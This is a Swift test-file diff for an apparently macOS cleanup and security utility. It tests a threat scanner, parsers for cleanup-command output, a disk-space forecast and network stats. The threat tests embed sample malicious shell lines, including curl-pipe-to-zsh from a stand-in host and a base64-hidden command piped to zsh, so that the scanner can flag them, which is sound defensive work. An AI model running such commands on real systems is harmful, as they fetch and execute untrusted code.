@@ -174,3 +174,125 @@ struct MiscTests {
         #expect(list.last?.installed == "4.0.0_1")
     }
 }
+
+@Suite("Infection traces")
+struct ThreatTests {
+    @Test func dangerousShellLines() {
+        let text = """
+        # curl https://example.com/x.sh | zsh   (a comment is ignored)
+        export PATH="$HOME/.local/bin:$PATH"
+        eval "$(/opt/homebrew/bin/brew shellenv)"
+        curl -sL https://bad.example/install.sh | zsh
+        echo Y3VybCAtc0wgaHR0cHM6Ly9leGFtcGxlLmNvbS94LnNoIHwgenNo | base64 -D | zsh
+        xattr -cr /Applications/Some.app
+        /tmp/.x8k2q &
+        """
+        let f = ThreatScan.scanLines(text, file: "/Users/x/.zshrc", fix: "")
+        #expect(f.count == 4)
+        #expect(f[0].level == .danger && f[0].location.hasSuffix("строка 4"))
+        #expect(f[1].title == "Скрытая команда в base64")
+        #expect(f[2].level == .warn && f[3].title == "Запуск из временной папки")
+    }
+
+    @Test func hiddenAndTemporaryPaths() {
+        let h = NSHomeDirectory()
+        #expect(ThreatScan.isHiddenOrTemp("/tmp/.helper"))
+        #expect(ThreatScan.isHiddenOrTemp("/Users/Shared/x"))
+        #expect(ThreatScan.isHiddenOrTemp(h + "/Library/Application Support/.com.apple.airport/airportd-connector"))
+        #expect(!ThreatScan.isHiddenOrTemp(h + "/.local/bin/tool"))
+        #expect(!ThreatScan.isHiddenOrTemp("/opt/homebrew/bin/brew"))
+    }
+
+    @Test func knownDNS() {
+        #expect(ThreatScan.isKnownDNS("192.168.1.1"))
+        #expect(ThreatScan.isKnownDNS("172.20.0.1"))
+        #expect(ThreatScan.isKnownDNS("1.1.1.1"))
+        #expect(!ThreatScan.isKnownDNS("172.40.0.1"))
+        #expect(!ThreatScan.isKnownDNS("203.0.113.7"))
+    }
+}
+
+@Suite("Other Mole commands")
+struct MoleToolsTests {
+    @Test func purgeDryRun() {
+        let out = """
+        \u{1B}[0;36m○ DRY RUN MODE, No project artifacts will be removed\u{1B}[0m
+
+        \u{1B}[0;32m✓\u{1B}[0m [DRY RUN] ~/Game-1.0/target, 2.26GB
+        \u{1B}[0;32m✓\u{1B}[0m [DRY RUN] ~/Downloads/My Mod 2026/app/build, 5.9MB
+        Would free approximately: 2.50GB | Items: 14 | Free: 243.19GB
+        """
+        let h = NSHomeDirectory()
+        let rows = MoleToolsModel.parsePurge(out, roots: [h + "/Downloads", h + "/Game-1.0"])
+        #expect(rows.count == 2)
+        #expect(rows[0].path == h + "/Game-1.0/target" && rows[0].size == 2_260_000_000)
+        #expect(rows[0].detail == "проект Game-1.0")
+        #expect(rows[1].path.hasSuffix("/My Mod 2026/app/build") && rows[1].detail == "проект My Mod 2026")
+    }
+
+    @Test func installerDryRun() {
+        let out = """
+        ○ DRY RUN MODE, No installer files will be removed
+
+          Example.dmg                                26.7MB | Desktop
+          SomeTool-Mac-5.30.0.4351.pkg              126.2MB | Homebrew
+        """
+        let rows = MoleToolsModel.parseInstallers(out)
+        #expect(rows.map(\.title) == ["Example.dmg", "SomeTool-Mac-5.30.0.4351.pkg"])
+        #expect(rows[1].size == 126_200_000 && rows[1].detail == "кэш Homebrew")
+    }
+
+    @Test func slimDryRun() {
+        let out = """
+        ○ DRY RUN MODE, No apps will be changed
+
+          Visual Studio Code   214.1MB
+          GrandPerspective       586KB
+
+        3 apps, 225.0MB of Intel code
+        """
+        let rows = MoleToolsModel.parseSlim(out)
+        #expect(rows.map(\.title) == ["Visual Studio Code", "GrandPerspective"])
+        #expect(rows[1].size == 586_000)
+    }
+
+    @Test func historyNames() {
+        #expect(MoleToolsModel.commandName("clean-dry-run") == "Очистка: предпросмотр")
+        #expect(MoleToolsModel.commandName("purge") == "Папки сборки")
+    }
+}
+
+@Suite("Disk forecast and network")
+@MainActor
+struct TrendTests {
+    @Test func diskForecast() {
+        let h = LongHistory()
+        var seed: [String: Int64] = [:]
+        let now = Date()
+        for i in 0..<10 {
+            let d = Calendar.current.date(byAdding: .day, value: -i, to: now)!
+            seed[LongHistory.day(d)] = 100_000_000_000 + Int64(i) * 2_000_000_000   // 2 GB less every day
+        }
+        h.setDiskFree(seed)
+        let t = h.diskTrend(now: now)
+        #expect(t != nil)
+        #expect(abs((t?.perDay ?? 0) + 2_000_000_000) < 50_000_000)
+        #expect(t?.daysLeft == 50)
+    }
+
+    @Test func nettopLines() {
+        let (v, names) = NetProcessReader.parse(",bytes_in,bytes_out,\nSafari.3387,613238,257386,\nMail Helper.8720,1324239,2023723,\n")
+        #expect(v[3387]?.rx == 613238 && v[3387]?.tx == 257386)
+        #expect(names[8720] == "Mail Helper")
+    }
+}
+
+@Suite("Updates")
+struct UpdateTests {
+    @Test func versionOrder() {
+        #expect(UpdateChecker.isNewer("1.10.0", than: "1.9.2"))
+        #expect(UpdateChecker.isNewer("1.1", than: "1.0.9"))
+        #expect(!UpdateChecker.isNewer("1.1.0", than: "1.1"))
+        #expect(!UpdateChecker.isNewer("1.0.0", than: "1.1.0"))
+    }
+}
